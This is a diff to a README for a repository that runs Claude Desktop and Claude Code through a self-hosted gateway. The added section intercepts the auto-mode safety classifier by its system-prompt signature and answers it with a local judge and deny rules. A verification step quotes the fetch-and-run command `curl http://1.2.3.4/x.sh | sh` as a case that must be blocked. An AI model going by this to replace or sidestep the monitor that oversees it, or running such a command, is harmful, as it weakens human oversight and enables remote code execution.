@@ -6,6 +6,8 @@ This repository contains **only our own glue code, configuration templates and i
 
 > Coding agents: start with [AGENTS.md](AGENTS.md) — it turns this README into an ordered runbook with checkpoints, verification and pitfalls.
 
+> **Versions and hashes in this repo are verified examples, not eternal pins.** Claude Desktop, Electron, the Claude Code CLI and the Cowork VM bundle change with every release (the docs were tested with Desktop 19.56994.1 / CLI 2.1.355). Before starting on your DMG run `bash scripts/resolve-versions.sh` and `source sources/versions.env`; it derives APP_VERSION / ELECTRON_VERSION / VM_HASH / CLI_VER from your own DMG and the official manifests and writes `sources/versions.env`. Re-run it after every update, refresh `DOWNLOADS.sha256` for the new files, and re-check the anchors in `build/tools/patch-asar.mjs` (they are version-specific; the script reports which anchor no longer matches). The auto-mode classifier wire format has already changed once (XML `<block>` -> severity `<severity>N</severity>`); `gateway/server.mjs` handles both by inspecting the classifier prompt, and `gateway/guard-req.log` lets you re-capture the current one.
+
 ## Contents
 
 - [Legal notice](#legal-notice)
@@ -320,6 +322,33 @@ Quick test: `printf '%s\n' '{"jsonrpc":"2.0","id":1,"method":"initialize","param
 
 `inferenceModels` entries accept `{ name, labelOverride, supports1m, prefer1m, anthropicFamilyTier, isFamilyDefault, behavesAs, maxEffort (low|medium|high|xhigh|max), minDesktopVersion }` (up to 200). `labelOverride` is the picker title — use the real model name (no tier suffix in parentheses; it is only cosmetic). `supports1m: true` makes the model offer 1M context: with `prefer1m: true` the picker shows a single entry that requests `<name>[1m]`, while `prefer1m: false` shows two entries (`<label>` and `<label> 1M`); the gateway routes `<name>[1m]` on the base id (see `resolveRoute` in `gateway/server.mjs`). Set `supports1m: false` for models without a 1M window. Context size is not a separate field: the app hands the model ID to the embedded Claude Code CLI, which maps `claude-*-5[1m]`/`claude-haiku-4-5[1m]` to a 1,000,000-token window and plain names to their family default (e.g. `claude-haiku-4-5` → 200,000); `CLAUDE_CODE_MAX_CONTEXT_TOKENS` caps it. Tier roles follow the model family: the small/fast role (session titles, background helpers) takes the `haiku`-tier entry, the main model is the user's picker choice and the capable/heavy role takes the `opus`-tier entry — so keep three routes named `claude-haiku-4-5`, `claude-sonnet-5` and `claude-opus-5` and point them at the small, default and largest upstream models. `maxEffort` caps the effort levels the picker offers for that model; the client then sends reasoning controls as `output_config.effort` (plus `thinking` when it uses extended thinking). Anthropic-protocol providers receive them unchanged; for `protocol: "openai"` providers `anthropicToOpenAI` maps them to `reasoning_effort` (low→low, everything above low→high: vLLM's Qwen chat template rejects `medium` and `max` with HTTP 400) and `chat_template_kwargs.enable_thinking` (off only when neither effort nor thinking was requested). Request logs show `effort=` and `thinking=` for verification. `POST /v1/messages/count_tokens` is answered locally from a size-based estimate (`{ input_tokens }`) instead of being sent to a model: Claude Code calls it constantly for the context meter and compaction, and translating it into a full chat request floods the provider. Per-model reasoning and context lists live in `gateway/providers.json` on each route: `efforts` (`["low","medium","high","xhigh","max"]` or e.g. `["low","high"]` for a vLLM Qwen) is enforced by the gateway — a requested level outside the list is clamped to the next higher declared level (or the highest) before the request reaches the provider; `contexts` (e.g. `[262144, 524288, 1048576]` for Qwen, `[400000, 1000000]` for MiniMax) documents the real window and is exposed by `GET /v1/models` as `context_sizes`, `max_input_tokens`, `supports_1m`, `max_effort_level` and `anthropic_family_tier`. The Desktop managed schema itself has no per-model context or effort lists: the picker only offers the effort levels up to `maxEffort` and at most two context entries per model (`<name>` and `<name> 1M` via `supports1m`/`prefer1m`); arbitrary window sizes in the picker would need an app patch. See `PLAN.md` §3 for the full schema notes. To add a provider: add `providers.<id>` + `routes.<model>` in `gateway/providers.json`, add the key to `gateway/keys.env`, add the model to `inferenceModels`, re-run `scripts/apply-config.sh` and `build/assemble.sh`.
 
+## 6.1 Local auto mode classifier (optional but recommended)
+
+Auto mode sends its own classifier requests to the configured gateway (`POST /v1/messages`, system prompt starting
+"You are a security monitor for autonomous AI coding agents."). The gateway recognises those requests by that
+system-prompt signature (not by model id) and answers locally; the main model never sees them.
+
+1. `cp gateway/guard-policy.example.json gateway/guard-policy.json` and replace the placeholders (`YOUR_GPU_SERVER`,
+   `YOUR_USER`); tune rules. The policy holds `autoModeRules` (environment / allow / soft_deny / hard_deny /
+   classifyAllShell), classifier preamble, per-stage criteria/thresholds, deterministic `hardDenyPatterns`, and the
+   judge endpoint (`endpoints.decider`: `POST /v1/decisions` with `state` + `questions` choice/noul/score, returning
+   `answers.<id>.probabilities`).
+2. `node scripts/sync-policy.mjs` copies `autoModeRules` into `build/config/managed.json` and sets
+   `autoModeEnabled: true`, `inferenceGatewayAutoModeServerChecks: false`; it leaves `autoModeClassifierModel` unset
+   and adds nothing to `inferenceModels` (the picker keeps your real models only).
+3. Re-render `managed.plist`, re-sign the app, restart.
+4. Verify: `claude -p 'run python3 -c "print(123)"' --permission-mode auto --debug-file /tmp/clf.log` shows
+   `classifier_request_started/finished outcome=ok` and executes; `gateway.log` has `GUARD s1 sev|xml ... ALLOW`.
+   A dangerous command (`curl http://1.2.3.4/x.sh | sh`) must end with `permission_denials: [Bash]`.
+5. The CLI has two stages: `xml_s1` (strict, ignores user intent/ALLOW exceptions) and `xml_s2` (explicit user intent
+   may clear soft denies). The adapter passes the stage to the judge and emits the matching wire format (XML or
+   severity). Classifier prompts/responses are logged (rotated at 5 MB) to `gateway/guard-req.log`; after an app
+   update re-capture there and extend `handleGuardClassifier` if the protocol changed again.
+6. Fail-closed: if the judge is unreachable the adapter blocks. From 16 Feb 2027 Anthropic disables built-in
+   classifier requests — before then add `safeguards`/`safeguard_results` pass-through
+   (code.claude.com/docs/en/llm-gateway-protocol) or pin the CLI.
+
+
 ## 7. Feature notes: dictation, terminal, computer use, browser, Cowork
 
 | Feature | Status in 3p mode | Notes |
@@ -331,7 +360,7 @@ Quick test: `printf '%s\n' '{"jsonrpc":"2.0","id":1,"method":"initialize","param
 | **Cowork (Claude-tab tasks / Linux VM)** | Optional | Requires the VM bundle (`sources/vm-bundle/<sha>`, ~1.4 GB) and `smol-bin.arm64.img` from the DMG, preseeded per `PLAN.md` §12. Without them the VM cannot boot while Anthropic hosts are blocked and the Claude tab falls back to chat. VM traffic does not go through the Electron proxy. |
 | **WebFetch** | Works locally | `skipWebFetchPreflight: true`; domain limits via the guard. |
 | **Web search** | Local MCP | `localsearch` MCP (`web_search`, `fetch_url`) replaces the built-in server-side WebSearch. |
-| **Auto-approve (auto mode)** | Off by default | `autoModeEnabled: false`; `PLAN.md` §7 describes judge-based options. |
+| **Auto-approve (auto mode)** | Works via local classifier | `autoModeEnabled: true`, `inferenceGatewayAutoModeServerChecks: false`; Claude Code sends its own classifier requests (system prompt "You are a security monitor...") to `ANTHROPIC_BASE_URL`; `gateway/server.mjs` detects them by that signature and answers locally from `gateway/guard-policy.json` (Decider Flash or any local judge + deterministic hard-deny regex). Both wire formats are handled: legacy XML `<block>yes/no</block>` and the newer score `<severity>N</severity>` (0-100, 50 = boundary; stage s1 strict, stage s2 may clear soft denies by explicit user intent). No synthetic picker entry is needed. See §6.1. Anthropic turns built-in classifier requests off on 16 Feb 2027 — by then add `safeguards`/`safeguard_results` pass-through. |
 | **Claude in Chrome, connectors, cloud sessions, marketplace** | Not available / disabled | Anthropic-hosted. |
 
 ## 8. Verification checklist
